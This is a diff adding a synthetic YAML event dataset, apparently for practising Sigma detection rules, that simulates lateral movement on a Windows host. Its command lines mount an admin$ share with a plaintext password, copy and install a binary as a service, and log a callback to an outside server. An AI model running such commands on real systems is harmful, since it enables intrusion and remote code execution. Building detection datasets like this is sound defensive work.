@@ -1,0 +1,88 @@
+# Ataque 028: net use al admin$ y copia de binario (spec B6 §7 — sección Práctica Sigma)
+#
+# 🔒 Dataset de la pista Sigma. Lo lee el motor, no la consola.
+# Formato: events.yaml (cadena) + noise.yaml (ruido del escenario,
+# vacío acá). Los FP se miden contra sigma-datasets/benign-*.
+#
+# Anti-spoiler: host, usuario, artefactos e ids propios — nada de
+# datos de SC-001 ni de ningún otro escenario del camino.
+- id: ax-028-e01
+  ts: '2026-05-29T21:03:11Z'
+  type: process_creation
+  host: WS-OPS-04
+  user: ACME\adm.solis
+  parent:
+    image: C:\Windows\System32\cmd.exe
+    pid: 3610
+  process:
+    image: C:\Windows\System32\net.exe
+    pid: 3655
+    cmdline: net.exe use \\10.0.14.8\admin$ /user:ACME\adm.solis Winter2026!
+  integrity: Medium
+- id: ax-028-e02
+  ts: '2026-05-29T21:03:20Z'
+  type: process_creation
+  host: WS-OPS-04
+  user: ACME\adm.solis
+  parent:
+    image: C:\Windows\System32\cmd.exe
+    pid: 3610
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 3688
+    cmdline: cmd.exe /c copy \\10.0.14.8\admin$\svcload.exe C:\Windows\Temp\svcload.exe
+  integrity: Medium
+- id: ax-028-e03
+  ts: '2026-05-29T21:03:26Z'
+  type: file_create
+  host: WS-OPS-04
+  user: ACME\adm.solis
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 3688
+  file:
+    path: C:\Windows\Temp\svcload.exe
+    name: svcload.exe
+  hashes:
+    sha256: 9a3d7b5f1c8e20469a3d7b5f1c8e20469a3d7b5f1c8e20469a3d7b5f1c8e2046
+- id: ax-028-e04
+  ts: '2026-05-29T21:03:40Z'
+  type: process_creation
+  host: WS-OPS-04
+  user: ACME\adm.solis
+  parent:
+    image: C:\Windows\System32\cmd.exe
+    pid: 3610
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 3720
+    cmdline: cmd.exe /c C:\Windows\Temp\svcload.exe --install
+  integrity: Medium
+- id: ax-028-e05
+  ts: '2026-05-29T21:03:45Z'
+  type: process_creation
+  host: WS-OPS-04
+  user: ACME\adm.solis
+  parent:
+    image: C:\Windows\System32\services.exe
+    pid: 900
+  process:
+    image: C:\Windows\Temp\svcload.exe
+    pid: 8120
+    cmdline: C:\Windows\Temp\svcload.exe -k netsvcs
+  integrity: System
+- id: ax-028-e06
+  ts: '2026-05-29T21:03:52Z'
+  type: network_connection
+  host: WS-OPS-04
+  user: ACME\adm.solis
+  process:
+    image: C:\Windows\Temp\svcload.exe
+    pid: 8120
+  dst:
+    ip: 91.219.236.44
+    port: 8080
+    hostname: ops-sync-live.net
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 1204
